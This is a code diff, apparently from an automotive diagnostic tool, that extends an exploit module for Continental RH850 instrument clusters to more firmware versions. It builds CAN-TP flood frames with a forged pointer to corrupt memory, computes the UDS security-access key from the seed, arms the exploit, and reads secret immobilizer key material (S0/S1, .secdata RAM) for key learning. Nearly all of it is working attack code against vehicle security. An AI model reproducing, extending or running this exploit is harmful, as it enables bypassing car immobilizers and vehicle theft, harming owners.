+        "ram_last_key_id_addr": 0xFEDF5410,
+        "ram_eel67_addr": 0xFEDF515A,
+        "ram_eel68_addr": 0xFEDF510C,
+        "ram_eel69_addr": 0xFEDF490C,
     },
 }
 
-
 def fpke_get_profile(profile: str | None = None) -> dict[str, Any]:
-    """Return the FPK_E address & applet profile dict for `'83a'`, `'1703'`, or `'1711'`."""
+    """Return the FPK_E address & applet profile dict for `'83a'`, `'5400'`, `'4320'`, `'1703'`, `'1711'`, `'1651'`, `'0640'`, or `'0510'`."""
     key = (profile or "83a").strip().lower()
     if key not in FPKE_PROFILES:
         raise ValueError(f"Unsupported FPK_E firmware profile: {profile!r} (expected one of {tuple(FPKE_PROFILES)})")
@@ -392,14 +707,33 @@ def fpke_detect_sw_profile(
     f189: str | None = None,
     f187: str | None = None,
 ) -> str:
-    """Detect FPK_E software profile (`'83a'`, `'1703'`, or `'1711'`) from UDS identification DIDs (`F189`, `F187`, `F191`)."""
+    """Detect FPK_E software profile (`'83a'`, `'5400'`, `'4320'`, `'1703'`, `'1711'`, `'1651'`, `'0640'`, `'0510'`) from UDS identification DIDs (`F189`, `F187`, `F191`)."""
     vals = {str(it.get("did", "")).upper(): str(it.get("value", "")).strip() for it in (ident or [])}
     sw = "".join((f189 if f189 is not None else vals.get("F189", "")).split()).upper()
     pn = "".join((f187 if f187 is not None else (vals.get("F187") or vals.get("F191") or "")).split()).upper()
     if sw.startswith("1711"):
         return "1711"
+    if sw.startswith("1651"):
+        return "1651"
+    if sw.startswith("0510") or (sw.startswith("05") and pn.startswith("17A")):
+        return "0510"
+    if sw.startswith("0640") or (sw.startswith("06") and pn.startswith(("5F0", "5E0", "6V0"))):
+        return "0640"
+    if sw.startswith("4320") or (sw.startswith("43") and pn.startswith("83A")):
+        return "4320"
+    if sw.startswith("5400") or (sw.startswith("54") and pn.startswith("83A")):
+        return "5400"
     if sw.startswith(("1703", "1701", "17", "16")):
         return "1703"
+    if not sw:
+        if pn.startswith("17A920790A"):
+            return "1651"
+        if pn.startswith("17A920790"):
+            return "0510"
+        if pn.startswith("83A920700B"):
+            return "4320"
+        if pn.startswith(("83A920700D", "83A920800B")):
+            return "5400"
     if pn.startswith(("5E0", "5G0", "5G1", "5NA", "3G0", "565", "5F0", "17A", "2GA", "6VA")):
         return "1703"
     return "83a"
@@ -624,13 +958,14 @@ def flood_payload(index: int, *, profile: str = "83a") -> bytes:
     prof = fpke_get_profile(profile)
     tpl = prof["template"]
     ptr_frame = int(prof["pointer_frame"])
+    ptr_off = int(prof.get("pointer_offset", 0))
     forged_ptr = int(prof["forged_ptr"])
     data = bytearray(tpl[index * 8 : index * 8 + 8])
     if len(data) != 8:
         raise ValueError(f"Invalid flood frame index: {index}")
     if index == ptr_frame:
-        data[:4] = forged_ptr.to_bytes(4, "little")
-    elif prof["name"] in ("1703", "1711") and index == ptr_frame - 1:
+        data[ptr_off : ptr_off + 4] = forged_ptr.to_bytes(4, "little")
+    elif ptr_off == 0 and int(prof.get("cantp_channel", 9)) == 3 and index == ptr_frame - 1:
         data[4:8] = forged_ptr.to_bytes(4, "little")
     return bytes(data)
 
@@ -653,7 +988,7 @@ def partition_chunks(size: int, chunk: int) -> list[int]:
 
 
 def verify_fpke_self_tests() -> None:
-    """Deterministic offline consistency checks for FPK_E templates, pointers, applets (83A / 1703 / 1711), and AES-128-CBC."""
+    """Deterministic offline consistency checks for FPK_E templates, pointers, applets (83A / 5400 / 4320 / 1703 / 1711 / 1651 / 0640 / 0510), and AES-128-CBC."""
     if len(FPKE_TEMPLATE) != 0x2000:
         raise RuntimeError(f"FPK_E template length mismatch: {len(FPKE_TEMPLATE)} != 8192")
     if hashlib.sha256(FPKE_TEMPLATE).hexdigest() != FPKE_TEMPLATE_SHA256:
@@ -675,6 +1010,18 @@ def verify_fpke_self_tests() -> None:
     if len(FPKE_UFLASH_BUF_PAYLOAD) != 132 or hashlib.sha256(FPKE_UFLASH_BUF_PAYLOAD).hexdigest() != FPKE_UFLASH_BUF_PAYLOAD_SHA256:
         raise RuntimeError("FPK_E UFlash buffer applet SHA-256 mismatch")
     for prof_name, prof in FPKE_PROFILES.items():
+        tpl = prof["template"]
+        if len(tpl) != 0x2000 or hashlib.sha256(tpl).hexdigest() != prof["template_sha256"]:
+            raise RuntimeError(f"FPK_E {prof_name} template length or SHA-256 mismatch")
+        ptr_frame = int(prof["pointer_frame"])
+        ptr_off = int(prof.get("pointer_offset", 0))
+        if int(prof["block_buffer"]) + 8 * ptr_frame + ptr_off != int(prof["cantp_ptr"]):
+            raise RuntimeError(f"FPK_E {prof_name} CanTp pointer frame calculation mismatch")
+        if int(prof["forged_ptr"]) + 6 != int(prof["level_address"]):
+            raise RuntimeError(f"FPK_E {prof_name} forged_ptr / level_address offset mismatch")
+        fp_frame = flood_payload(ptr_frame, profile=prof_name)
+        if fp_frame[ptr_off : ptr_off + 4] != int(prof["forged_ptr"]).to_bytes(4, "little"):
+            raise RuntimeError(f"FPK_E {prof_name} forged pointer frame payload mismatch")
         bf_app = build_fpke_bflash_buf_applet(prof_name)
         if not (64 <= len(bf_app) <= 256) or not bf_app.startswith(bytes.fromhex("e59740009236a000e62f2000")):
             raise RuntimeError(f"Invalid BFlash buffer applet for {prof_name}: len={len(bf_app)}")
@@ -841,7 +1188,9 @@ class FpkeCanLink:
                 }
                 if interface == "slcan":
                     kwargs["tty_baudrate"] = tty_baudrate
-                self.bus = can.interface.Bus(**kwargs)
+                from contitool.can.transport import _validate_and_open_can_bus
+
+                self.bus = _validate_and_open_can_bus(kwargs)
                 if interface == "slcan":
                     _tune_slcan_bus(self.bus)
                 self._owns_bus = True
@@ -1792,10 +2141,22 @@ def _check_fpke_link_support(
         if not getattr(link, "_last_ident_sw", "") and not getattr(link, "_last_ident_pn", ""):
             with contextlib.suppress(Exception):
                 _read_sw_profile(link)
-        sup = fpke_support_info(
-            f189=getattr(link, "_last_ident_sw", ""),
-            f187=getattr(link, "_last_ident_pn", ""),
-        )
+        last_sw = getattr(link, "_last_ident_sw", "")
+        last_pn = getattr(link, "_last_ident_pn", "")
+        sup = fpke_support_info(f189=last_sw, f187=last_pn)
+        if not sup["verified"] and (last_sw or last_pn):
+            extra_ident: list[dict[str, str]] = [
+                {"did": "F189", "value": last_sw},
+                {"did": "F187", "value": last_pn},
+            ]
+            for did_hex, did_cmd in (("F197", b"\x22\xf1\x97"), ("F17C", b"\x22\xf1\x7c"), ("F19E", b"\x22\xf1\x9e")):
+                with contextlib.suppress(Exception):
+                    r_did = link.request_uds(did_cmd, 0x62, timeout=0.6)
+                    val_str = r_did[3:].decode("latin1", errors="ignore").strip("\x00 ")
+                    if val_str:
+                        extra_ident.append({"did": did_hex, "value": val_str})
+            if len(extra_ident) > 2:
+                sup = fpke_support_info(extra_ident, f189=last_sw, f187=last_pn)
     if sup["warning"] and not getattr(link, "_support_warned", False):
         link._support_warned = True
         reporter.warning(sup["warning"])
@@ -1803,35 +2164,31 @@ def _check_fpke_link_support(
 
 
 def _refine_link_profile_from_stack(link: FpkeCanLink, *, force: bool = False) -> dict[str, Any]:
-    """Refine `link.sw_profile` (`'83a'` vs `'1703'` vs `'1711'`) from the live `0x23`/`0x3D` stack return word."""
+    """Refine `link.sw_profile` (`'83a'`, `'5400'`, `'4320'`, `'1703'`, `'1711'`, `'1651'`, `'0640'`, `'0510'`) from the live `0x23`/`0x3D` stack return word."""
     cur = getattr(link, "sw_profile", None)
     if not force and getattr(link, "_stack_profile_verified", False) and cur in FPKE_PROFILES:
         return _resolve_link_profile(link)
-    if cur in ("1703", "1711"):
+    by_saved_ret: dict[int, list[tuple[str, bytes]]] = {}
+    for p_name, p_dict in FPKE_PROFILES.items():
+        s_addr = int(p_dict["saved_return"])
+        c_bytes = int(p_dict["caller_return"]).to_bytes(4, "little")
+        by_saved_ret.setdefault(s_addr, []).append((p_name, c_bytes))
+
+    probe_addrs: list[int] = []
+    if cur in FPKE_PROFILES:
+        probe_addrs.append(int(FPKE_PROFILES[cur]["saved_return"]))
+    for s_addr in by_saved_ret:
+        if s_addr not in probe_addrs:
+            probe_addrs.append(s_addr)
+
+    for s_addr in probe_addrs:
         with contextlib.suppress(Exception):
-            ret_17 = fpke_read_memory_0x23(link, FPKE_1703_SAVED_RETURN, 4, timeout=1.0)
-            if ret_17 == FPKE_1711_CALLER_RETURN.to_bytes(4, "little"):
-                link.sw_profile = "1711"
-                link._stack_profile_verified = True
-                return _resolve_link_profile(link)
-            if ret_17 == FPKE_1703_CALLER_RETURN.to_bytes(4, "little"):
-                link.sw_profile = "1703"
-                link._stack_profile_verified = True
-                return _resolve_link_profile(link)
-    with contextlib.suppress(Exception):
-        ret_83a = fpke_read_memory_0x23(link, FPKE_SAVED_RETURN, 4, timeout=1.0)
-        if ret_83a == FPKE_CALLER_RETURN.to_bytes(4, "little"):
-            link.sw_profile = "83a"
-            link._stack_profile_verified = True
-            return _resolve_link_profile(link)
-    with contextlib.suppress(Exception):
-        ret_17 = fpke_read_memory_0x23(link, FPKE_1703_SAVED_RETURN, 4, timeout=1.0)
-        if ret_17 == FPKE_1711_CALLER_RETURN.to_bytes(4, "little"):
-            link.sw_profile = "1711"
-            link._stack_profile_verified = True
-        elif ret_17 == FPKE_1703_CALLER_RETURN.to_bytes(4, "little"):
-            link.sw_profile = "1703"
-            link._stack_profile_verified = True
+            ret_word = fpke_read_memory_0x23(link, s_addr, 4, timeout=1.0)
+            for p_name, c_bytes in by_saved_ret[s_addr]:
+                if ret_word == c_bytes:
+                    link.sw_profile = p_name
+                    link._stack_profile_verified = True
+                    return _resolve_link_profile(link)
     return _resolve_link_profile(link)
 
 
@@ -1961,7 +2318,19 @@ def fpke_establish_level8(
             )
     elif getattr(link, "_explicit_sw_profile", None) is None:
         _probe_link_sw_profile(link, force=True)
-    _check_fpke_link_support(link, reporter=reporter)
+    sup = _check_fpke_link_support(link, reporter=reporter)
+    if sup.get("non_continental"):
+        raise RuntimeError(
+            str(
+                sup.get("warning")
+                or tr(
+                    "Подключена приборная панель стороннего производителя (Bosch / Visteon / JCI). "
+                    "Модуль FPK_E поддерживает только приборные панели Continental RH850.",
+                    "Connected instrument cluster is not a Continental unit (Bosch / Visteon / JCI). "
+                    "The FPK_E module only supports Continental RH850 instrument clusters.",
+                )
+            )
+        )
     prof = _resolve_link_profile(link)
     prof_name = str(prof["name"])
     ptr_frame = int(prof["pointer_frame"])
@@ -1975,34 +2344,48 @@ def fpke_establish_level8(
         key_bytes = ((seed_int + 0xB80B) & 0xFFFFFFFF).to_bytes(4, "big")
         link.request_uds(b"\x27\x04" + key_bytes, 0x67, timeout=2.0)
     link.request_uds(bytes.fromhex("2ef198010203040506"), 0x6E, timeout=2.0)
-    link.request_uds(bytes.fromhex("2e051401"), 0x6E, timeout=4.0, allow_pending=True)
-    link.request_uds(b"\x3e\x00", 0x7E, timeout=2.0)
-
-    link.drain_rx(quick=True)
-    for idx, payload in enumerate(FPKE_ARM_FRAMES):
-        link.send_frame(FPKE_ARM_ID, payload, extended=True)
-        if idx + 1 < len(FPKE_ARM_FRAMES):
-            time.sleep(0.1)
-
-    arm_deadline = time.monotonic() + 2.0
     armed = False
-    while time.monotonic() < arm_deadline:
-        rem = arm_deadline - time.monotonic()
-        try:
-            msg = link.receive_frame(FPKE_ARM_RESPONSE_ID, extended=True, timeout=rem)
-        except TimeoutError:
-            break
-        raw = bytes(msg.data)
-        if raw[:2] == b"\x14\x02":
-            armed = True
-            break
-        if raw[:2] == b"\x14\xef":
-            raise RuntimeError(
-                tr(
-                    f"Панель приборов отклонила EC arming на 0x1BFCA2EE ({raw.hex(' ').upper()}).",
-                    f"Cluster rejected EC arming on 0x1BFCA2EE ({raw.hex(' ').upper()}).",
+    for arm_attempt in range(2):
+        if arm_attempt > 0:
+            with contextlib.suppress(Exception):
+                link.send_frame(FPKE_ARM_ID, b"\x06\x00\x00\x00\x00\x00\x00\x00", extended=True)
+                time.sleep(0.05)
+                link.request_uds(b"\x10\x03", 0x50, timeout=2.0)
+                s_retry = link.request_uds(b"\x27\x03", 0x67, timeout=2.0)
+                if len(s_retry) == 6:
+                    s_val = int.from_bytes(s_retry[2:6], "big")
+                    if s_val != 0:
+                        k_val = ((s_val + 0xB80B) & 0xFFFFFFFF).to_bytes(4, "big")
+                        link.request_uds(b"\x27\x04" + k_val, 0x67, timeout=2.0)
+        link.request_uds(bytes.fromhex("2e051401"), 0x6E, timeout=4.0, allow_pending=True)
+        link.request_uds(b"\x3e\x00", 0x7E, timeout=2.0)
+
+        link.drain_rx(quick=True)
+        for idx, payload in enumerate(FPKE_ARM_FRAMES):
+            link.send_frame(FPKE_ARM_ID, payload, extended=True)
+            if idx + 1 < len(FPKE_ARM_FRAMES):
+                time.sleep(0.1)
+
+        arm_deadline = time.monotonic() + 2.0
+        while time.monotonic() < arm_deadline:
+            rem = arm_deadline - time.monotonic()
+            try:
+                msg = link.receive_frame(FPKE_ARM_RESPONSE_ID, extended=True, timeout=rem)
+            except TimeoutError:
+                break
+            raw = bytes(msg.data)
+            if raw[:2] == b"\x14\x02":
+                armed = True
+                break
+            if raw[:2] == b"\x14\xef":
+                raise RuntimeError(
+                    tr(
+                        f"Панель приборов отклонила EC arming на 0x1BFCA2EE ({raw.hex(' ').upper()}).",
+                        f"Cluster rejected EC arming on 0x1BFCA2EE ({raw.hex(' ').upper()}).",
+                    )
                 )
-            )
+        if armed:
+            break
     if not armed:
         raise RuntimeError(
             tr(
@@ -2037,7 +2420,16 @@ def fpke_establish_level8(
         time.sleep(post_exploit_sleep)
     link.start_keepalive()
 
-    cflash_control = fpke_verify_level8_control(link)
+    try:
+        cflash_control = fpke_verify_level8_control(link)
+    except Exception:
+        with contextlib.suppress(Exception):
+            link.send_frame(FPKE_ARM_ID, bytes.fromhex("0600000000000000"), extended=True)
+        with contextlib.suppress(Exception):
+            link.request_uds(b"\x11\x01", 0x51, timeout=0.6)
+        with contextlib.suppress(Exception):
+            link.request_uds(b"\x11\x03", 0x51, timeout=0.6)
+        raise
     prof = _resolve_link_profile(link)
     reporter.can_log(
         tr(
@@ -2119,15 +2511,16 @@ def _applet_ram_guard(
     exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
 
     saved_return = fpke_read_memory_0x23(link, saved_ret_addr, 4)
-    if saved_return != exp_caller_ret and prof["name"] in ("1703", "1711"):
-        if saved_return == FPKE_1711_CALLER_RETURN.to_bytes(4, "little"):
-            link.sw_profile = "1711"
-            prof = _resolve_link_profile(link)
-            exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
-        elif saved_return == FPKE_1703_CALLER_RETURN.to_bytes(4, "little"):
-            link.sw_profile = "1703"
-            prof = _resolve_link_profile(link)
-            exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
+    if saved_return != exp_caller_ret:
+        for cand_name, cand_prof in FPKE_PROFILES.items():
+            if (
+                int(cand_prof["saved_return"]) == saved_ret_addr
+                and saved_return == int(cand_prof["caller_return"]).to_bytes(4, "little")
+            ):
+                link.sw_profile = cand_name
+                prof = _resolve_link_profile(link)
+                exp_caller_ret = int(prof["caller_return"]).to_bytes(4, "little")
+                break
     if saved_return != exp_caller_ret:
         raise RuntimeError(
             f"Unexpected saved return at 0x{saved_ret_addr:08X}: {saved_return.hex()} "
@@ -3528,17 +3921,24 @@ def fpke_extract_live_s0_s1_from_coil(
     link.request_uds(b"\x10\x60", 0x50, timeout=2.0)
 
     _, detected_r68_base, _ = _detect_fpke_nvm_ram_bases(link)
-    is_17xx = getattr(link, "sw_profile", None) in ("1703", "1711") or detected_r68_base == FPKE_1703_RAM_EEL68_ADDR
-    if is_17xx:
-        candidates: tuple[tuple[str, int, int | None, int | None, int | None], ...] = (
-            ("SW 1703 Slot RAM (0xFEDF5650)", FPKE_1703_RAM_S0_ADDR, FPKE_1703_RAM_SLOTS_FLAG_ADDR, FPKE_1703_RAM_RECOG_STATE_ADDR, FPKE_1703_RAM_LAST_KEY_ID_ADDR),
-            ("SW 1703 EEL 0x69 RAM (0xFEDF4A58)", FPKE_1703_RAM_EEL69_ADDR, None, None, None),
-        )
-    else:
-        candidates = (
-            ("SW 83A Slot RAM (0xFEDF2D44)", FPKE_83A_RAM_S0_ADDR, FPKE_83A_RAM_SLOTS_FLAG_ADDR, FPKE_83A_RAM_RECOG_STATE_ADDR, FPKE_83A_RAM_LAST_KEY_ID_ADDR),
-            ("SW 83A EEL 0x69 RAM (0xFEDF1E2C)", FPKE_83A_RAM_EEL69_ADDR, None, None, None),
-        )
+    active_prof = _resolve_link_profile(link)
+    for p_dict in FPKE_PROFILES.values():
+        if int(p_dict["ram_eel68_addr"]) == detected_r68_base:
+            active_prof = p_dict
+            break
+    p_tag = str(active_prof["name"]).upper()
+    s0_a = int(active_prof["ram_s0_addr"])
+    e69_a = int(active_prof["ram_eel69_addr"])
+    candidates: tuple[tuple[str, int, int | None, int | None, int | None], ...] = (
+        (
+            f"SW {p_tag} Slot RAM (0x{s0_a:08X})",
+            s0_a,
+            int(active_prof["ram_slots_flag_addr"]),
+            int(active_prof["ram_recog_state_addr"]),
+            int(active_prof["ram_last_key_id_addr"]),
+        ),
+        (f"SW {p_tag} EEL 0x69 RAM (0x{e69_a:08X})", e69_a, None, None, None),
+    )
 
     deadline = time.monotonic() + max(0.3, poll_timeout)
     last_recog_state: int | None = None
@@ -3610,9 +4010,9 @@ def fpke_extract_live_s0_s1_from_coil(
                 link.request_uds(b"\x10\x60", 0x50, timeout=1.5)
                 fpke_write_memory_0x3d(link, restored_kessy[0], bytes([restored_kessy[1]]))
 
-    # Fallback: if expected CRC-32(A/B) are known, scan .secdata RAM (0xFEDF1D00..0xFEDF5A00) in 256-byte pages
+    # Fallback: if expected CRC-32(A/B) are known, scan .secdata RAM (0xFEDF1D00..0xFEDF6400) in 256-byte pages
     if expected_crc_a_le and expected_crc_b_le:
-        for page_addr in range(0xFEDF1D00, 0xFEDF5A00, 0xE0):
+        for page_addr in range(0xFEDF1D00, 0xFEDF6400, 0xE0):
             reporter.check_cancelled()
             with contextlib.suppress(Exception):
                 chunk = fpke_read_memory_0x23(link, page_addr, 0x100)
@@ -3649,29 +4049,36 @@ def fpke_extract_live_s0_s1_from_coil(
 
 
 def _detect_fpke_nvm_ram_bases(link: FpkeCanLink, kc_hex: str = "") -> tuple[int, int, int]:
-    """Return `(r67_base, r68_base, r69_base)` in `.secdata` RAM for SW 83A vs SW 1703 / 1711."""
+    """Return `(r67_base, r68_base, r69_base)` in `.secdata` RAM for the active FPK_E firmware profile."""
+    cur_key = getattr(link, "sw_profile", None)
+    active_prof = _resolve_link_profile(link)
+    active_bases = (
+        int(active_prof["ram_eel67_addr"]),
+        int(active_prof["ram_eel68_addr"]),
+        int(active_prof["ram_eel69_addr"]),
+    )
+    cand_bases: list[tuple[int, int, int]] = []
+    for p_name in ([cur_key] if cur_key in FPKE_PROFILES else []) + list(FPKE_PROFILES):
+        p_dict = FPKE_PROFILES[str(p_name)]
+        b_tup = (int(p_dict["ram_eel67_addr"]), int(p_dict["ram_eel68_addr"]), int(p_dict["ram_eel69_addr"]))
+        if b_tup not in cand_bases:
+            cand_bases.append(b_tup)
+
     kc_clean = "".join(kc_hex.split())
     if len(kc_clean) == 32:
         kc_bytes = bytes.fromhex(kc_clean)
+        for b67, b68, b69 in cand_bases:
+            with contextlib.suppress(Exception):
+                if fpke_read_memory_0x23(link, b68 + 0x26, 16) == kc_bytes:
+                    return b67, b68, b69
+    if cur_key in FPKE_PROFILES and cur_key != "83a":
+        return active_bases
+    for b67, b68, b69 in cand_bases:
         with contextlib.suppress(Exception):
-            kc_83a = fpke_read_memory_0x23(link, FPKE_83A_RAM_EEL68_ADDR + 0x26, 16)
-            if kc_83a == kc_bytes:
-                return FPKE_83A_RAM_EEL67_ADDR, FPKE_83A_RAM_EEL68_ADDR, FPKE_83A_RAM_EEL69_ADDR
-        with contextlib.suppress(Exception):
-            kc_1703 = fpke_read_memory_0x23(link, FPKE_1703_RAM_EEL68_ADDR + 0x26, 16)
-            if kc_1703 == kc_bytes:
-                return FPKE_1703_RAM_EEL67_ADDR, FPKE_1703_RAM_EEL68_ADDR, FPKE_1703_RAM_EEL69_ADDR
-    if getattr(link, "sw_profile", None) in ("1703", "1711"):
-        return FPKE_1703_RAM_EEL67_ADDR, FPKE_1703_RAM_EEL68_ADDR, FPKE_1703_RAM_EEL69_ADDR
-    with contextlib.suppress(Exception):
-        mode_83a = fpke_read_memory_0x23(link, FPKE_83A_RAM_EEL68_ADDR + 0x49, 1)[0]
-        if mode_83a <= 5:
-            return FPKE_83A_RAM_EEL67_ADDR, FPKE_83A_RAM_EEL68_ADDR, FPKE_83A_RAM_EEL69_ADDR
-    with contextlib.suppress(Exception):
-        mode_1703 = fpke_read_memory_0x23(link, FPKE_1703_RAM_EEL68_ADDR + 0x49, 1)[0]
-        if mode_1703 <= 5:
-            return FPKE_1703_RAM_EEL67_ADDR, FPKE_1703_RAM_EEL68_ADDR, FPKE_1703_RAM_EEL69_ADDR
-    return FPKE_83A_RAM_EEL67_ADDR, FPKE_83A_RAM_EEL68_ADDR, FPKE_83A_RAM_EEL69_ADDR
+            mode_val = fpke_read_memory_0x23(link, b68 + 0x49, 1)[0]
+            if mode_val <= 5:
+                return b67, b68, b69
+    return active_bases
 
 
 def fpke_prepare_additive_coil_learning(
